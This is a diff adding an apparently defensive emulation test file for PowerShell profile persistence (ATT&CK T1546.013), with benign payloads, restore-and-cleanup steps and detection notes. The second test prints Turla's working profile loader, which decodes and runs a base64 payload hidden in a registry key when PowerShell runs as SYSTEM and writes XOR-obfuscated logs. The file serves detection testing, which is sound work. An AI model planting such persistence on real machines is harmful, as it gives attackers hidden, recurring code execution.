@@ -1,0 +1,169 @@
+attack_technique: T1546.013
+display_name: 'Event Triggered Execution: PowerShell Profile'
+tactics:
+  - persistence
+  - privilege-escalation
+description: Adversaries add code to PowerShell profile scripts, which run every time PowerShell starts without
+  -NoProfile, to persist.
+defenses:
+  - Monitoring profile files for changes.
+  - Constrained language mode and signing requirements for scripts.
+tests:
+  - id: 05a3fa34-9daf-4c22-afa3-3968d98ba0a2
+    name: Start-Process line appended to the PowerShell profile
+    description: Appends Start-Process calc.exe to the user's PowerShell profile and starts PowerShell, which runs
+      the profile and starts the calculator.
+    source:
+      type: art
+      art_guid: 090e5aa5-32b6-473b-a49b-21e843a56896
+      art_name: Append malicious start-process cmdlet
+      changes: The profile is saved first and restored byte for byte, or removed if it did not exist (ART deletes
+        the last line, which breaks the profile if it had no trailing line); success checks a calculator started;
+        cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      exe_path:
+        description: Program the profile starts.
+        type: string
+        default: calc.exe
+      ps_profile:
+        description: Profile file.
+        type: string
+        default: $PROFILE
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.013-calc.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1546.013" | Out-Null
+        $prof = "#{ps_profile}"
+        if (Test-Path $prof) { Copy-Item $prof "$env:TEMP\simtest-T1546.013\profile.orig" -Force } else { New-Item -ItemType File -Path "$env:TEMP\simtest-T1546.013\profile.absent" -Force | Out-Null }
+        New-Item -ItemType Directory -Force -Path (Split-Path $prof) | Out-Null
+        Add-Content $prof -Value ""
+        Add-Content $prof -Value "Start-Process #{exe_path}"
+        & "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe" -ExecutionPolicy Bypass -Command exit
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1546.013-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "the profile did not start the calculator"; exit 1 }
+        exit 0
+    success_criteria: Starting PowerShell runs the profile and a calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.013-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.013-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        $prof = "#{ps_profile}"
+        if (Test-Path "$env:TEMP\simtest-T1546.013\profile.orig") { Copy-Item "$env:TEMP\simtest-T1546.013\profile.orig" $prof -Force; if ((Get-FileHash $prof).Hash -eq (Get-FileHash "$env:TEMP\simtest-T1546.013\profile.orig").Hash) { Remove-Item "$env:TEMP\simtest-T1546.013" -Recurse -Force } }
+        elseif (Test-Path "$env:TEMP\simtest-T1546.013\profile.absent") { Remove-Item $prof -Force -ErrorAction SilentlyContinue; if (-not (Test-Path $prof)) { Remove-Item "$env:TEMP\simtest-T1546.013" -Recurse -Force } }
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1546.013") { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1546.013-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.013-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.013-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: Writes to PowerShell profile files (Microsoft.PowerShell_profile.ps1, profile.ps1) by anything but the
+        user editing them, especially lines that start processes or decode payloads; PowerShell started without -NoProfile
+        running unexpected code.
+      false_positives: Users and administrators customise their profiles; profiles that start programs or read registry
+        payloads are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1546/013/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.013/T1546.013.yaml
+
+  - id: 3e6beb94-e6b1-410e-85b7-1c84fa31178c
+    name: Turla's PowerShell profile with a registry-stored payload
+    description: Stores a base64 payload in an Internet Explorer ActiveX Compatibility registry key and writes Turla's
+      PowerShell profile, which decodes and runs that payload whenever PowerShell starts as SYSTEM, logging to C:\Users\Public\Downloads\thumbs.ini;
+      then starts PowerShell.
+    source:
+      type: art
+      art_guid: b5d7e195-4b66-428a-b6d5-04d671a13869
+      art_name: Turla Malicious Powershell Profile for Persistence
+      changes: The profile is saved and restored byte for byte; the runner saves and restores the registry value (ART
+        exports and re-imports the key); skipped if thumbs.ini already exists, so cleanup can delete it; waits 5 seconds
+        instead of 30; success checks the profile and payload were written.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ps_profile:
+        description: Profile file.
+        type: string
+        default: $PROFILE
+      benign_payload:
+        description: PowerShell the payload runs.
+        type: string
+        default: Get-Date
+    dependencies:
+      - check: if (Test-Path "C:\Users\Public\Downloads\thumbs.ini") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: C:\Users\Public\Downloads\thumbs.ini does not exist yet
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Internet Explorer\ActiveX Compatibility\{226ed533-f1b0-481d-ad26-0ae78bce81d7}
+        value: ''
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1546.013" | Out-Null
+        $prof = "#{ps_profile}"
+        if (Test-Path $prof) { Copy-Item $prof "$env:TEMP\simtest-T1546.013\profile.orig" -Force } else { New-Item -ItemType File -Path "$env:TEMP\simtest-T1546.013\profile.absent" -Force | Out-Null }
+        $regPath = "HKLM:\SOFTWARE\Microsoft\Internet Explorer\ActiveX Compatibility\{226ed533-f1b0-481d-ad26-0ae78bce81d7}"
+        if (-not (Test-Path $regPath)) { New-Item -Path $regPath -Force | Out-Null }
+        Set-Item -Path $regPath -Value ([Convert]::ToBase64String([Text.Encoding]::ASCII.GetBytes('#{benign_payload}')))
+        $profileContent = @'
+        try
+        {
+            $SystemProc = (Get-WmiObject 'Win32_Process' | ?{$_.ProcessId -eq $PID} | % {Invoke-WmiMethod -InputObject $_ -Name 'GetOwner'} | ?{(Get-WmiObject -Class Win32_Account -Filter "name='$($_.User)'").SID -eq "S-1-5-18"})
+            if ("$SystemProc" -ne "")
+            {
+              $([Convert]::ToBase64String($([Text.Encoding]::ASCII.GetBytes("<m>$([DateTime]::Now.ToString('G')): STARTED </m>") | %{ $_ -bxor 0xAA })) + "|") | Out-File 'C:\Users\Public\Downloads\thumbs.ini' -Append
+              [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String((Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Internet Explorer\ActiveX Compatibility\{226ed533-f1b0-481d-ad26-0ae78bce81d7}').'(Default)')) | iex
+            }
+        }
+        catch{$([Convert]::ToBase64String($([Text.Encoding]::ASCII.GetBytes("<m>$([DateTime]::Now.ToString('G')): $_ </m>") | %{ $_ -bxor 0xAA })) + "|") | Out-File 'C:\Users\Public\Downloads\thumbs.ini' -Append}
+        '@
+        New-Item -ItemType Directory -Path (Split-Path $prof) -Force | Out-Null
+        Set-Content $prof -Value $profileContent -Force
+        Start-Process powershell.exe -ArgumentList "-Command", "Start-Sleep -Seconds 5" -Wait -WindowStyle Hidden
+        if (-not (Select-String -Path $prof -SimpleMatch "226ed533" -Quiet) -or -not (Get-Item $regPath).GetValue("")) { exit 1 }
+        exit 0
+    success_criteria: The profile and the registry payload are in place.
+    cleanup:
+      shell: powershell
+      command: |
+        $prof = "#{ps_profile}"
+        if (Test-Path "$env:TEMP\simtest-T1546.013\profile.orig") { Copy-Item "$env:TEMP\simtest-T1546.013\profile.orig" $prof -Force; if ((Get-FileHash $prof).Hash -eq (Get-FileHash "$env:TEMP\simtest-T1546.013\profile.orig").Hash) { Remove-Item "$env:TEMP\simtest-T1546.013" -Recurse -Force } }
+        elseif (Test-Path "$env:TEMP\simtest-T1546.013\profile.absent") { Remove-Item $prof -Force -ErrorAction SilentlyContinue; if (-not (Test-Path $prof)) { Remove-Item "$env:TEMP\simtest-T1546.013" -Recurse -Force } }
+        Remove-Item "C:\Users\Public\Downloads\thumbs.ini" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1546.013") -or (Test-Path "C:\Users\Public\Downloads\thumbs.ini"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to PowerShell profile files (Microsoft.PowerShell_profile.ps1, profile.ps1) by anything but the
+        user editing them, especially lines that start processes or decode payloads; PowerShell started without -NoProfile
+        running unexpected code. Values under Internet Explorer\ActiveX Compatibility holding base64.
+      false_positives: Users and administrators customise their profiles; profiles that start programs or read registry
+        payloads are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1546/013/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.013/T1546.013.yaml
+    threat_actors:
+      - G0010
